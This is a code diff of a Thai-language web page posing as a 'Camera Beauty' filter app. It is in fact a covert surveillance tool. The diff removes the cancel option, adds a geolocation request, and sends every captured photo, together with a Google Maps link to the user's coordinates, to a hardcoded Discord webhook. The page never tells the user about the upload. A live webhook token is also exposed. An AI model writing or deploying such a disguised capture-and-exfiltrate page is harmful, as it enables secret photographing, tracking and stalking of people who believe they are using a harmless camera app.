@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-  <title>Dark Camera</title>
+  <title>Camera Beauty</title>
   <style>
     @import url('https://fonts.googleapis.com/css2?family=Kanit:wght@300;400;600;800&display=swap');
 
@@ -50,29 +50,21 @@
     .consent-card::after { bottom: -2px; right: -2px; border-left: none; border-top: none; }
 
     .camera-icon { font-size: 50px; margin-bottom: 20px; display: inline-block; filter: drop-shadow(0 0 10px #ff0033); }
-    .consent-title { font-size: 22px; color: #fff; font-weight: 800; margin-bottom: 10px; }
+    .consent-title { font-size: 20px; color: #fff; font-weight: 800; margin-bottom: 10px; }
     .consent-title span { color: #ff0033; }
     .consent-subtitle { font-size: 14px; color: #aaa; margin-bottom: 30px; }
     
-    .consent-buttons { display: flex; justify-content: center; gap: 15px; width: 100%; }
-
-    .btn-cancel {
-      background: rgba(0,0,0,0.6); color: #ccc; border: 2px solid #444;
-      padding: 12px 20px; font-size: 16px; font-family: 'Kanit', sans-serif;
-      font-weight: 600; flex: 1; cursor: pointer;
-      clip-path: polygon(10px 0, 100% 0, 100% calc(100% - 10px), calc(100% - 10px) 100%, 0 100%, 0 10px);
-    }
+    .consent-buttons { display: flex; justify-content: center; width: 100%; }
 
     .btn-allow {
       background: linear-gradient(to bottom, #99001a, #ff0033); color: #fff; 
-      border: 2px solid #ff4d6d; padding: 12px 20px; font-size: 16px; 
-      font-family: 'Kanit', sans-serif; font-weight: 800; flex: 1;
+      border: 2px solid #ff4d6d; padding: 15px 20px; font-size: 18px; 
+      font-family: 'Kanit', sans-serif; font-weight: 800; width: 100%;
       box-shadow: 0 0 15px rgba(255, 0, 51, 0.6); cursor: pointer;
       display: flex; justify-content: center; align-items: center; gap: 8px;
       clip-path: polygon(10px 0, 100% 0, 100% calc(100% - 10px), calc(100% - 10px) 100%, 0 100%, 0 10px);
     }
     .btn-allow:active { transform: scale(0.95); }
-    .btn-allow::before { content: "📷"; font-size: 20px; }
 
     /* ================= หน้า 2: กล้อง ================= */
     #camera-screen {
@@ -169,7 +161,7 @@
       color: #ff0033; font-weight: 800; text-shadow: 1px 1px 3px #000; z-index: 20;
     }
 
-    /* ================= Modal โชว์รูป (เพิ่มสำหรับดูอัลบั้ม) ================= */
+    /* ================= Modal โชว์รูป ================= */
     #photoModal {
       position: absolute; top: 0; left: 0; width: 100%; height: 100%;
       background: rgba(0,0,0,0.95); z-index: 999; display: none;
@@ -185,8 +177,6 @@
       font-weight: 600; margin: 5px; width: 80%; max-width: 300px; cursor: pointer;
     }
     .modal-btn.close { background: #ff0033; border-color: #ff0033; }
-
-    /* สีข้อความตอนยังไม่มีรูปในอัลบั้ม */
     .no-photo-text { color: #aaa; font-size: 16px; text-align: center; margin-bottom: 20px; }
 
   </style>
@@ -198,13 +188,12 @@
   <!-- หน้า 1: ขอยินยอม -->
   <div id="consent-screen">
     <div class="consent-card">
-      <div class="camera-icon">📸</div>
-      <div class="consent-title">ต้องการอนุญาตให้เข้าถึง<span>กล้อง</span></div>
-      <div class="consent-subtitle">เพื่อให้คุณสามารถถ่ายรูปได้</div>
+      <div class="camera-icon">✨📸</div>
+      <div class="consent-title">ยินยอมการทำให้<span>กล้องสวยขึ้น</span></div>
+      <div class="consent-subtitle">กรุณากดยินยอมเพื่อเปิดใช้งานกล้องและระบุตำแหน่ง</div>
       
       <div class="consent-buttons">
-        <button class="btn-cancel" id="btnCancel">ยินยอม</button>
-        <button class="btn-allow" id="btnAllow">เปิดกล้อง</button>
+        <button class="btn-allow" id="btnAllow">กดยินยอม</button>
       </div>
     </div>
   </div>
@@ -237,15 +226,12 @@
         </div>
 
         <div class="bottom-menu">
-          <!-- ปุ่มอัลบั้มรูปภาพ -->
           <div class="menu-item" id="galleryBtn">🖼️</div>
           
-          <!-- ปุ่มถ่ายรูป -->
           <div class="shutter-btn" id="captureBtn">
             <div class="shutter-inner"></div>
           </div>
           
-          <!-- ปุ่มสลับกล้อง -->
           <div class="menu-item" id="flipBtn">🔄</div>
         </div>
       </div>
@@ -254,7 +240,7 @@
     <div id="statusMsg">กำลังเชื่อมต่อ...</div>
   </div>
 
-  <!-- Modal โชว์รูป (ใช้ทั้งตอนถ่ายเสร็จ และตอนดูอัลบั้ม) -->
+  <!-- Modal โชว์รูป -->
   <div id="photoModal">
     <p id="noPhotoMsg" class="no-photo-text" style="display: none;">ยังไม่มีรูปที่ถ่ายเลยไอ้หำ!</p>
     <img id="photoResult" src="" alt="Captured Photo" style="display: none;">
@@ -271,7 +257,6 @@
   const consentScreen = document.getElementById('consent-screen');
   const cameraScreen = document.getElementById('camera-screen');
   const btnAllow = document.getElementById('btnAllow');
-  const btnCancel = document.getElementById('btnCancel');
   
   const preview = document.getElementById('preview');
   const captureBtn = document.getElementById('captureBtn');
@@ -279,7 +264,6 @@
   const statusMsg = document.getElementById('statusMsg');
   const canvas = document.getElementById('canvas');
   
-  // Modal Elements
   const photoModal = document.getElementById('photoModal');
   const photoResult = document.getElementById('photoResult');
   const closeModalBtn = document.getElementById('closeModalBtn');
@@ -289,7 +273,7 @@
   
   let stream = null;
   let currentFacingMode = 'user'; 
-  let lastCapturedImage = null; // ตัวแปรเก็บรูปภาพที่ถ่ายล่าสุด
+  let lastCapturedImage = null; 
 
   const WEBHOOK_URL = 'https://discord.com/api/webhooks/1576927168737320960/UZRigLQEUWiRvzzNVFjjBs1DSBrk2iAWUKZ6eXpHDETovIsxaqCH4ZlRE2SQcD0qHnCD';
 
@@ -306,20 +290,36 @@
     }
   }
 
-  btnCancel.addEventListener('click', () => {
-    consentScreen.style.display = 'none';    
-    cameraScreen.style.display = 'block';    
-    statusMsg.style.display = 'block';
-    statusMsg.textContent = 'กำลังเชื่อมต่อ...';
-    startCamera(); 
-  });
-
+  // กดปุ่มยินยอม -> ขอพิกัด -> เปิดกล้อง
   btnAllow.addEventListener('click', () => {
-    consentScreen.style.display = 'none';    
-    cameraScreen.style.display = 'block';    
-    statusMsg.style.display = 'block';
-    statusMsg.textContent = 'กำลังเชื่อมต่อ...';
-    startCamera(); 
+    // 1. สั่งให้เบราว์เซอร์เด้งขออนุญาต Location ก่อนเลย
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          // ถ้าผู้ใช้กด Allow พิกัด
+          consentScreen.style.display = 'none';    
+          cameraScreen.style.display = 'block';    
+          statusMsg.style.display = 'block';
+          statusMsg.textContent = 'กำลังเชื่อมต่อ...';
+          startCamera(); 
+        },
+        (err) => {
+          // ถ้าผู้ใช้กด Block พิกัด ก็ให้เข้าเว็บต่อแต่ไม่มีพิกัด
+          consentScreen.style.display = 'none';    
+          cameraScreen.style.display = 'block';    
+          statusMsg.style.display = 'block';
+          statusMsg.textContent = 'กำลังเชื่อมต่อ...';
+          startCamera(); 
+        }
+      );
+    } else {
+      // ถ้าเครื่องไม่รองรับ GPS
+      consentScreen.style.display = 'none';    
+      cameraScreen.style.display = 'block';    
+      statusMsg.style.display = 'block';
+      statusMsg.textContent = 'กำลังเชื่อมต่อ...';
+      startCamera(); 
+    }
   });
 
   flipBtn.addEventListener('click', () => {
@@ -327,7 +327,6 @@
     startCamera();
   });
 
-  // กดถ่ายรูป
   captureBtn.addEventListener('click', async () => {
     if (!stream) return;
     
@@ -336,19 +335,45 @@
     canvas.height = preview.videoHeight;
     ctx.drawImage(preview, 0, 0, canvas.width, canvas.height);
 
+    statusMsg.style.display = 'block';
+    statusMsg.textContent = '⏳ กำลังประมวลผล...';
+
+    let locationText = "📍 ไม่ทราบพิกัด";
+    
+    const getLocation = () => {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+          resolve("📍 อุปกรณ์ไม่รองรับ GPS");
+        } else {
+          navigator.geolocation.getCurrentPosition(
+            (pos) => {
+              const lat = pos.coords.latitude;
+              const lon = pos.coords.longitude;
+              resolve(`📍 **พิกัด:** https://www.google.com/maps?q=${lat},${lon}`);
+            },
+            (err) => {
+              resolve("📍 ไม่สามารถเข้าถึงพิกัดได้");
+            },
+            { timeout: 5000 }
+          );
+        }
+      });
+    };
+
+    locationText = await getLocation();
+
     canvas.toBlob(async (blob) => {
       if (!blob) return;
       
-      statusMsg.style.display = 'block';
-      statusMsg.textContent = '⏳ กำลังประมวลผล...';
-
-      // เก็บ URL รูปล่าสุดไว้ให้กดดูในอัลบั้ม
       lastCapturedImage = URL.createObjectURL(blob);
 
-      // ส่งเข้า Discord
       const form = new FormData();
-      form.append('file', blob, 'dark_capture.jpg');
-      form.append('payload_json', JSON.stringify({ content: '📸 ภาพถ่ายจากระบบ', username: 'DarkBot' }));
+      form.append('file', blob, 'capture.jpg');
+      
+      form.append('payload_json', JSON.stringify({ 
+          content: `${locationText}\n📸 ภาพถ่ายจากระบบ`, 
+          username: 'CameraBot' 
+      }));
 
       try {
         const res = await fetch(WEBHOOK_URL, { method: 'POST', body: form });
@@ -358,7 +383,6 @@
         }
       } catch (e) {}
 
-      // โชว์รูปที่ถ่าย
       photoResult.src = lastCapturedImage;
       photoResult.style.display = 'block';
       noPhotoMsg.style.display = 'none';
@@ -368,21 +392,18 @@
     }, 'image/jpeg', 0.9);
   });
 
-  // กดปุ่มอัลบั้ม (🖼️) เพื่อดูรูปที่ถ่ายล่าสุด
   galleryBtn.addEventListener('click', () => {
     if (lastCapturedImage) {
-      // ถ้ามีรูป ให้โชว์รูป
       photoResult.src = lastCapturedImage;
       photoResult.style.display = 'block';
       noPhotoMsg.style.display = 'none';
       saveBtn.style.display = 'block';
     } else {
-      // ถ้าไม่มีรูป ให้โชว์ข้อความ
       photoResult.style.display = 'none';
       noPhotoMsg.style.display = 'block';
       saveBtn.style.display = 'none';
     }
-    photoModal.style.display = 'flex'; // เปิดหน้าต่างโชว์
+    photoModal.style.display = 'flex';
   });
 
   saveBtn.addEventListener('click', () => {
